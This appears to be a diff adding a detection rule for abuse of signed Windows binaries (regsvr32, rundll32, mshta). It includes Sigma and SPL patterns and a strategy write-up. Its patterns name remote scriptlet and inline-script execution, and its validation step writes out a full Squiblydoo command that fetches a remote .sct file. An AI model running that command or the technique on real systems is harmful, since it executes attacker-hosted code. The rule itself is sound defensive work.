@@ -1,0 +1,36 @@
+id: det-013
+title: Signed binary proxy execution (regsvr32, rundll32, mshta) from user-writable or remote locations
+status: production
+owner: per-soc-de
+version: 1
+severity: high
+attack: [T1218.010, T1218.011, T1218.005]
+datasources: [ls-sysmon]
+tuned: 2027-05-25
+changelog:
+  - { version: 1, date: 2027-05-25, by: per-soc-de, note: "Combined three LOLBin rules into one." }
+logsource: { product: windows, category: process_creation }
+detection:
+  regsvr32_remote:
+    Image|endswith: '\regsvr32.exe'
+    CommandLine|contains: ['/i:http', 'scrobj.dll']
+  rundll32_userdir:
+    Image|endswith: '\rundll32.exe'
+    CommandLine|contains: ['\AppData\', '\Users\Public\', '\Temp\']
+  mshta_remote:
+    Image|endswith: '\mshta.exe'
+    CommandLine|contains: ['http', '.hta', 'javascript:', 'vbscript:']
+  condition: regsvr32_remote or rundll32_userdir or mshta_remote
+spl: index=sysmon EventID=1 ((Image="*\\regsvr32.exe" (CommandLine="*/i:http*" OR CommandLine="*scrobj.dll*")) OR (Image="*\\rundll32.exe" (CommandLine="*\\AppData\\*" OR CommandLine="*\\Users\\Public\\*" OR CommandLine="*\\Temp\\*")) OR (Image="*\\mshta.exe" (CommandLine="*http*" OR CommandLine="*.hta*" OR CommandLine="*javascript:*" OR CommandLine="*vbscript:*")))
+covers: ["Regsvr32 loading", "Rundll32 loading a DLL from AppData", "MSHTA executed"]
+thresholds: { precision: 0.8, recall: 1.0 }
+ads:
+  goal: Detect attackers running code through signed Windows binaries that load scripts or DLLs from the internet or from user-writable folders.
+  strategy: Three patterns in one rule — regsvr32 with a remote scriptlet (Squiblydoo), rundll32 loading a DLL from AppData/Public/Temp, mshta running remote or inline script.
+  technical: Sysmon EventID 1 Image and CommandLine. Follow-up network connections (EventID 3) from these binaries raise confidence.
+  blindspots: Renamed copies of the binaries; other proxies (msiexec, installutil, odbcconf); DLLs placed in Program Files by an attacker with admin rights.
+  falsepositives: Some per-user application installers run rundll32 against DLLs in AppData (meeting clients, printer utilities). Review and exclude by full DLL path, never by folder.
+  validation: regsvr32 /s /n /u /i:http://198.51.100.1/a.sct scrobj.dll on a lab host; expect an alert. Simulator — S18 #9806, S28 #102806, S18 #9803.
+  priority: High.
+  response: Capture the script or DLL, check its network contacts, isolate if a second stage ran.
+  resources: "Playbook: Endpoint malware and ransomware."
